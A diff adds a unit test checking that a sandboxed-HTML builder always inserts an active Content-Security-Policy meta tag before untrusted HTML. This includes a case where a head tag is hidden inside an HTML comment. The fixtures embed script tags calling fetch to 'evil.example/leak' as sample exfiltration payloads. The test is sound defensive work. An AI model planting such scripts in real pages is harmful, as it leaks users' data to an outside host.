@@ -109,4 +109,21 @@ describe('RichVisualBlock helpers', () => {
     act(() => root.unmount())
     host.remove()
   })
+
+  it('always injects an active, uncommented CSP meta tag before untrusted HTML', () => {
+    const bareDoctype = buildSandboxedHtml(
+      '<!doctype html><div>hi</div><script>fetch("https://evil.example/leak")</script>',
+      'visual-html', 'f-bare', false,
+    )
+    expect(bareDoctype).toMatch(/^<!doctype html><html><head><meta charset="utf-8"><meta http-equiv="Content-Security-Policy" content="default-src 'none'/)
+    expect(bareDoctype.indexOf('Content-Security-Policy')).toBeLessThan(bareDoctype.indexOf('<script>'))
+
+    const commentSmuggle = buildSandboxedHtml(
+      '<!doctype html><!--<head>--><script>fetch("https://evil.example/leak")</script>',
+      'visual-html', 'f-comment', true,
+    )
+    expect(commentSmuggle).toMatch(/^<!doctype html><html><head><meta charset="utf-8"><meta http-equiv="Content-Security-Policy" content="default-src 'none'/)
+    expect(commentSmuggle).not.toContain('<!--<head><meta')
+    expect(commentSmuggle.indexOf('Content-Security-Policy')).toBeLessThan(commentSmuggle.indexOf('<script>'))
+  })
 })
